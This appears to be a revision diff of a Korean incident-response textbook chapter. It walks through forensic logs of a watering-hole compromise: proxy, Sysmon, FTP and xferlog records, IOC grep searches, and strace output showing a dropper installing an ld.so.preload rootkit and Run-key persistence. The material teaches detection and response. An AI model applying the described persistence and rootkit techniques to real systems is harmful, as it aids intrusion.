 <text x="470" y="94" class="t-m">+0.416</text><text x="560" y="94" class="t-sk">② 숨은 요청 302</text>
 <text x="470" y="124" class="t-m">+0.619</text><text x="560" y="124" class="t-sk">③ 랜딩 페이지</text>
@@ -740,7 +740,7 @@ Dec  8 09:10:03 fw01 kernel: FWD-OUT IN=eth1 OUT=eth0 SRC=10.0.0.16 DST=198.51.1
 <text x="470" y="184" class="t-m">+3.093</text><text x="560" y="184" class="t-sk">⑤ 실행 파일</text>
 <text x="470" y="226" class="t-m">+63.89</text><text x="560" y="226" class="t-sk">⑥ 첫 비콘</text>
 <text x="470" y="256" class="t-m">+125.4</text><text x="560" y="256" class="t-sk">⑦ 둘째 비콘</text>
-<text x="580" y="292" class="t-c t-sb">①→⑤ 3.1초, 사용자 조작 없음</text>
+<text x="580" y="292" class="t-c t-sb">①→⑤ 약 3초, 사용자 조작 없음</text>
 </svg>
 <figcaption><b>그림 K18-12</b> 프록시 로그 일곱 줄을 연쇄로 다시 그린 것. 오른쪽은 첫 요청 기준 경과 초(1행 시각을 뺀 값)다. 경유지는 피해자이기도 하다. 차단할 곳은 유포지와 C&amp;C다.</figcaption>
 </figure>
@@ -768,15 +768,15 @@ $ python3 -c 'import sys, urllib.parse; print(urllib.parse.unquote(sys.argv[1]))
 2026-12-08 01:12:04.020  11  C:\Users\kim\AppData\Local\Temp\update.exe      파일 생성 C:\Users\kim\AppData\Roaming\Microsoft\Windows\svchost.exe
 2026-12-08 01:12:04.115  13  C:\Users\kim\AppData\Local\Temp\update.exe      값 설정 HKU\S-1-5-21-…-1104\Software\Microsoft\Windows\CurrentVersion\Run\WindowsUpdate
 2026-12-08 01:12:04.300   1  C:\Users\kim\AppData\Roaming\Microsoft\Windows\svchost.exe  프로세스 생성, 부모 update.exe
-2026-12-08 01:13:04.001   3  C:\Users\kim\AppData\Roaming\Microsoft\Windows\svchost.exe  TCP 10.10.5.23:50122 → 10.10.1.5:3128</code></pre>
+2026-12-08 01:13:03.870   3  C:\Users\kim\AppData\Roaming\Microsoft\Windows\svchost.exe  TCP 10.10.5.23:50122 → 10.10.1.5:3128</code></pre>
 
 <p>Get-WinEvent로 뽑은 Sysmon 이벤트를 한 줄씩 줄여 적었다. ID 1은 프로세스 생성, 3은 네트워크 연결, 11은 파일 생성, 13은 레지스트리 값 설정이다.</p>
 
 <ul>
-<li><strong>1~2행</strong>: 브라우저 프로세스가 임시 폴더에 실행 파일을 만들고, 그 파일이 <strong>브라우저를 부모로</strong> 실행됐다. 사용자가 내려받아 더블클릭했다면 부모는 탐색기(explorer.exe)다. 브라우저가 직접 실행 파일을 띄운 것은 취약점 공격으로 브라우저의 실행 흐름이 넘어간 근거다. UTC 01:12:03은 KST 10:12:03, 프록시 로그 5행(+3.1초)과 맞는다.</li>
+<li><strong>1~2행</strong>: 브라우저 프로세스가 임시 폴더에 실행 파일을 만들고, 그 파일이 <strong>브라우저를 부모로</strong> 실행됐다. 사용자가 내려받아 더블클릭했다면 부모는 탐색기(explorer.exe)다. 브라우저가 직접 실행 파일을 띄운 것은 취약점 공격으로 브라우저의 실행 흐름이 넘어간 근거다. UTC 01:12:03은 KST 10:12:03, 프록시 로그 5행(1행에서 약 3초 뒤)과 맞는다.</li>
 <li><strong>3행</strong>: 자신을 <code>svchost.exe</code>라는 이름으로 사용자 프로필 아래에 복사한다. 진짜 svchost.exe는 <code>C:\Windows\System32</code>에만 있다. 이름이 아니라 경로로 판단한다.</li>
 <li><strong>4행</strong>: 사용자 Run 키에 그 경로를 등록한다. 로그온할 때마다 다시 실행되는 지속성 장치다. Sysmon은 HKCU를 <code>HKU\사용자SID</code>로 적는다.</li>
-<li><strong>6행</strong>: 위장 svchost가 밖으로 나가려고 연결을 연다. 목적지가 프록시(10.10.1.5:3128)로 찍힌 것은 이 회사가 명시적 프록시를 쓰기 때문이다. 실제 목적지는 프록시 로그 6행(10:13:04, 같은 순간)에서 확인한다. 단말 기록과 프록시 기록을 시각으로 이어야 하는 이유다.</li>
+<li><strong>6행</strong>: 위장 svchost가 밖으로 나가려고 연결을 연다. 목적지가 프록시(10.10.1.5:3128)로 찍힌 것은 이 회사가 명시적 프록시를 쓰기 때문이다. 실제 목적지는 프록시 로그 6행(10:13:04에 기록, 1열 − 2열로 구한 시작 시각 10:13:03.882, 연결 직후)에서 확인한다. 단말 기록과 프록시 기록을 시각으로 이어야 하는 이유다.</li>
 </ul>
 
 <figure class="fig">
@@ -875,12 +875,12 @@ $ python3 -c 'import sys, urllib.parse; print(urllib.parse.unquote(sys.argv[1]))
 
 <h3>증거 ① 표적 조직 쪽: 프록시 로그</h3>
 
-<pre><code>1 1796607072.208     96 10.20.3.14 TCP_MISS/200 18233 GET http://assoc.example.org/js/common.js - HIER_DIRECT/203.0.113.30 application/javascript
+<pre><code>1 1796607072.208     96 10.20.3.14 TCP_MISS/200 18561 GET http://assoc.example.org/js/common.js - HIER_DIRECT/203.0.113.30 application/javascript
 2 1796607072.415    143 10.20.3.14 TCP_MISS/200 41233 GET http://198.51.100.88/jq/jquery-ui.min.js - HIER_DIRECT/198.51.100.88 application/javascript
 3 1796607074.902    522 10.20.3.14 TCP_MISS/200 188416 GET http://198.51.100.88/jq/ui.dat - HIER_DIRECT/198.51.100.88 application/octet-stream</code></pre>
 
 <ul>
-<li><strong>1행</strong>: 2026-12-07 10:31:12 KST, 협회 사이트의 공통 스크립트 파일을 받았다. 18,233바이트.</li>
+<li><strong>1행</strong>: 2026-12-07 10:31:12 KST, 협회 사이트의 공통 스크립트 파일을 받았다. 응답 헤더를 포함해 18,561바이트.</li>
 <li><strong>2행</strong>: 0.2초 뒤 협회와 상관없는 IP에서 널리 쓰는 라이브러리 이름의 파일을 받았다. 정상 jQuery UI라면 공식 배포처나 협회 자체 서버에서 받는 것이 보통이다. 41,233바이트.</li>
 <li><strong>3행</strong>: 이어서 같은 IP에서 이진 파일 188KB. 감염 단계다.</li>
 </ul>
@@ -890,7 +890,7 @@ $ python3 -c 'import sys, urllib.parse; print(urllib.parse.unquote(sys.argv[1]))
 
 <ul>
 <li>회사 밖 분석 환경(다른 공인 IP)에서 같은 주소를 요청했다. <code>-o /dev/null</code>로 본문은 버리고 <code>-w</code>로 상태 코드와 받은 바이트 수만 찍는다. 200 응답에 <strong>0바이트</strong>다.</li>
-<li>회사 IP에서는 41,233바이트, 밖에서는 0바이트. 유포 서버가 <strong>요청한 곳의 IP를 보고 골라서</strong> 공격 코드를 준다. 외부 점검 업체가 아무것도 찾지 못한 이유다.</li>
+<li>회사 IP에서는 41,233바이트(헤더 포함, 본문만 해도 수만 바이트), 밖에서는 본문 0바이트. 유포 서버가 <strong>요청한 곳의 IP를 보고 골라서</strong> 공격 코드를 준다. 외부 점검 업체가 아무것도 찾지 못한 이유다.</li>
 </ul>
 
 <figure class="fig">
@@ -921,14 +921,14 @@ $ python3 -c 'import sys, urllib.parse; print(urllib.parse.unquote(sys.argv[1]))
 $ grep 'webadmin' /var/log/vsftpd.log | grep -E 'LOGIN|UPLOAD' | tail -3
 Thu Dec  3 17:40:05 2026 [pid 2210] [webadmin] OK LOGIN: Client "203.0.113.40"
 Mon Dec  7 02:14:20 2026 [pid 3311] [webadmin] OK LOGIN: Client "203.0.113.99"
-Mon Dec  7 02:14:33 2026 [pid 3311] [webadmin] OK UPLOAD: Client "203.0.113.99", "/var/www/html/js/common.js", 18233 bytes, 412.50Kbyte/sec
+Mon Dec  7 02:14:33 2026 [pid 3313] [webadmin] OK UPLOAD: Client "203.0.113.99", "/var/www/html/js/common.js", 18233 bytes, 412.50Kbyte/sec
 $ grep 'common.js' /var/log/xferlog
 Mon Dec  7 02:14:33 2026 1 203.0.113.99 18233 /var/www/html/js/common.js b _ i r webadmin ftp 0 * c</code></pre>
 
 <ul>
 <li><strong>diff</strong>: 저장소(git)의 원본과 서버의 실제 파일을 비교했다. <code>412a413</code>은 "원본 412행 뒤에 서버 파일의 413행이 추가됨"이다. 추가된 한 줄은 페이지가 열릴 때 <code>script</code> 요소를 만들어 유포 서버의 스크립트를 불러온다. <code>//</code>로 시작하는 주소는 현재 페이지와 같은 프로토콜(http 또는 https)을 쓰라는 뜻이다.</li>
-<li><strong>vsftpd(Very Secure FTP Daemon) 로그</strong>: 평소 협회 사무실 IP(203.0.113.40)에서 업무 시간에 로그인하던 webadmin 계정이 12월 7일 새벽 2시에 처음 보는 IP(203.0.113.99)로 로그인했다. 앞선 로그인 실패가 없으므로 무차별 대입이 아니라 <strong>이미 알고 있는 암호</strong>로 들어왔다. FTP는 암호를 평문으로 보내므로 도청, 운영자 PC의 악성코드, 다른 사이트와의 암호 재사용 등을 원인 후보로 조사한다.</li>
-<li><strong>xferlog</strong>: 열 순서는 시각, 전송 시간(초), 원격 호스트, 바이트 수, 파일 이름, 전송 형식(b 이진), 특수 처리(_ 없음), 방향(i 들어옴 = 업로드), 접근 방식(r 실계정), 사용자 이름, 서비스, 인증 방식(0 없음), 인증된 사용자 ID(*), 완료 상태(c 완료)다. 크기 18,233바이트가 표적 조직 프록시 로그 1행의 크기와 같다. 변조된 파일이 그대로 방문자에게 나갔다는 연결 고리다. xferlog 형식은 <a href="../../pilgi/vol2-concepts/s17-logs-audit-tools-concept.html#s4">필기 SECTION 17의 4절</a>에 있다.</li>
+<li><strong>vsftpd(Very Secure FTP Daemon) 로그</strong>: 평소 협회 사무실 IP(203.0.113.40)에서 업무 시간에 로그인하던 webadmin 계정이 12월 7일 새벽 2시에 처음 보는 IP(203.0.113.99)로 로그인했다. 앞선 로그인 실패가 없으므로 무차별 대입이 아니라 <strong>이미 알고 있는 암호</strong>로 들어왔다. FTP는 암호를 평문으로 보내므로 도청, 운영자 PC의 악성코드, 다른 사이트와의 암호 재사용 등을 원인 후보로 조사한다. 로그인 줄과 업로드 줄의 pid가 다른 것은 vsftpd가 로그인을 처리하는 프로세스와 로그인 뒤 전송을 맡는 세션 프로세스를 나누어 쓰기 때문이다. pid가 달라도 같은 사용자·같은 클라이언트 IP·13초 간격이므로 한 세션으로 잇는다.</li>
+<li><strong>xferlog</strong>: 열 순서는 시각, 전송 시간(초), 원격 호스트, 바이트 수, 파일 이름, 전송 형식(b 이진), 특수 처리(_ 없음), 방향(i 들어옴 = 업로드), 접근 방식(r 실계정), 사용자 이름, 서비스, 인증 방식(0 없음), 인증된 사용자 ID(*), 완료 상태(c 완료)다. 업로드된 파일 크기는 18,233바이트다. 표적 조직 프록시 로그 1행의 18,561바이트에서 응답 헤더 약 330바이트를 빼면 이 크기와 맞는다(Squid의 바이트 수는 헤더를 포함하므로 두 값이 똑같다면 오히려 다른 파일을 의심한다). 변조된 파일이 그대로 방문자에게 나갔다는 연결 고리다. 정확히 맞추려면 회사 쪽에 남은 그 파일의 해시와 서버 파일의 해시를 비교한다. xferlog 형식은 <a href="../../pilgi/vol2-concepts/s17-logs-audit-tools-concept.html#s4">필기 SECTION 17의 4절</a>에 있다.</li>
 </ul>
 
 <figure class="fig">
@@ -1115,7 +1115,7 @@ id=PC-ANALYST-7F3A&amp;os=10.0&amp;v=2.1&amp;st=idle</code></pre>
 
 <p>4절 web02에서 확보한 드로퍼(Dropper, 다른 악성 파일을 떨어뜨려 설치하는 프로그램)를 리눅스 분석 VM에서 root로 실행하며 <code>strace</code>로 시스템 호출을 기록했다. root로 실행한 것은 실제 침입자가 root 권한으로 실행했을 때의 행위를 모두 보려는 것이다.</p>
 
-<pre><code>$ sudo strace -f -e trace=process,file,network -o trace.txt ./sample
+<pre><code>$ sudo strace -f -e trace=%process,%file,%network -o trace.txt ./sample
 $ grep -E 'execve|openat|clone|connect|unlink' trace.txt     (일부 줄 생략, 주소값 줄임)
 3101  execve("./sample", ["./sample"], 0x7ffc… /* 22 vars */) = 0
 3101  openat(AT_FDCWD, "/usr/lib/x86_64-linux-gnu/.cache/kdevtmpd", O_WRONLY|O_CREAT|O_TRUNC, 0755) = 3
@@ -1127,7 +1127,7 @@ $ grep -E 'execve|openat|clone|connect|unlink' trace.txt     (일부 줄 생략,
 3101  unlink("./sample") = 0</code></pre>
 
 <ul>
-<li><strong>명령</strong>: <code>-f</code>는 자식 프로세스까지 따라간다(그래서 줄 앞에 PID가 붙는다). <code>-e trace=process,file,network</code>는 프로세스 생성·종료, 파일 이름을 받는 호출, 네트워크 호출만 고른다. <code>-o</code>는 결과 파일.</li>
+<li><strong>명령</strong>: <code>-f</code>는 자식 프로세스까지 따라간다(그래서 줄 앞에 PID가 붙는다). <code>-e trace=%process,%file,%network</code>는 프로세스 생성·종료, 파일 이름을 받는 호출, 네트워크 호출만 고른다. 앞의 <code>%</code>는 호출 묶음(class)이라는 표시다. <code>%</code> 없는 옛 표기(<code>trace=process</code>)도 아직 동작하지만 권장되지 않는다. <code>-o</code>는 결과 파일.</li>
 <li><strong>2~3행</strong>: 숨김 디렉터리에 실행 파일을, 시스템 라이브러리 디렉터리에 그럴듯한 이름의 공유 라이브러리를 쓴다(<code>O_CREAT|O_TRUNC</code> 새로 만들기, 0755 실행 권한).</li>
 <li><strong>4행</strong>: <code>/etc/ld.so.preload</code>에 덧붙인다(<code>O_APPEND</code>). 4절에서 본 라이브러리 선적재형 루트킷의 설치 장면이다.</li>
 <li><strong>5~6행</strong>: 자식을 만들어 숨긴 실행 파일을 실행하면서 프로세스 이름(argv[0])을 <code>[kdevtmpd]</code>로 준다. 4절에서 busybox ps로 본 커널 스레드 위장 이름이다.</li>
@@ -1198,7 +1198,7 @@ $ grep -E 'execve|openat|clone|connect|unlink' trace.txt     (일부 줄 생략,
 <!-- ====================================================== 8 -->
 <h2 id="s8">8. 범위 확인·근절·복구와 보고</h2>
 
-<p>범위 확인(Scoping)은 한 시스템의 분석에서 얻은 침해 지표로 조직 전체의 기록을 검색해, 같은 공격에 영향을 받은 시스템·계정·데이터를 모두 찾아내는 일이다. 3~7절의 사고는 모두 경보가 난 한 대에서 시작했지만, 5절의 10.10.9.12처럼 경보 없이 감염된 시스템이 있었다. 대응 절차 전체(국내 7단계, NIST 4단계)와 격리·근절·복구의 정의는 <a href="../../pilgi/vol2-concepts/s28-bcp-incident-concept.html#s10">필기 SECTION 28의 10절</a>에 있다.</p>
+<p>범위 확인(Scoping)은 한 시스템의 분석에서 얻은 침해 지표로 조직 전체의 기록을 검색해, 같은 공격에 영향을 받은 시스템·계정·데이터를 모두 찾아내는 일이다. 3~7절의 사고는 모두 경보가 난 한 대에서 시작했지만, 5절의 10.10.9.12처럼 경보 없이 감염된 시스템이 있었다. 대응 절차 전체(국내 7단계, NIST SP 800-61 Rev.2의 4단계)는 <a href="../../pilgi/vol2-concepts/s28-bcp-incident-concept.html#s9">필기 SECTION 28의 9절</a>, 격리·근절·복구의 정의는 <a href="../../pilgi/vol2-concepts/s28-bcp-incident-concept.html#s10">10절</a>에 있다.</p>
 
 <figure class="fig">
 <svg viewBox="0 0 720 250" role="img" xmlns="http://www.w3.org/2000/svg"><title>침해 지표 검색의 반복 고리</title><defs><marker id="k18m22" viewBox="0 0 10 10" refX="9" refY="5" markerWidth="7" markerHeight="7" orient="auto"><path class="ah" d="M0 0L10 5L0 10z"/></marker></defs>
@@ -1227,13 +1227,14 @@ $ zcat -f /var/log/squid/access.log* | grep -F -f ioc-net.txt | awk '{print $3}'
      45 10.10.9.12
      31 10.20.3.14
      27 10.20.3.22
+     19 10.20.3.31
      12 10.20.5.7
       2 10.10.7.41</code></pre>
 
 <ul>
 <li><code>zcat -f</code>: 압축된 옛 로그(.gz)는 풀고, 압축되지 않은 파일은 그대로 출력한다. 순환된 로그까지 한 번에 검색하려는 것이다.</li>
 <li><code>grep -F -f ioc-net.txt</code>: 파일의 각 줄을 정규식이 아닌 고정 문자열(-F)로, 여러 패턴을 한꺼번에(-f) 찾는다. IP의 점(.)이 정규식에서 "아무 문자"로 해석되는 문제를 피한다.</li>
-<li><code>sort -rn</code>: 횟수(숫자)의 내림차순. 10.20.5.7은 경보 목록에 없던 PC다. 워터링 홀(6절)의 네 번째 피해자로, 바로 분석 대상에 넣는다.</li>
+<li><code>sort -rn</code>: 횟수(숫자)의 내림차순. 경보가 난 R&amp;D팀 PC 세 대(10.20.3.14·10.20.3.22·10.20.3.31)가 모두 나왔고, 10.20.5.7은 경보 목록에 없던 PC다. 워터링 홀(6절)의 네 번째 피해자로, 바로 분석 대상에 넣는다.</li>
 </ul>
 
 <h3>근절: 정리할까, 다시 설치할까</h3>
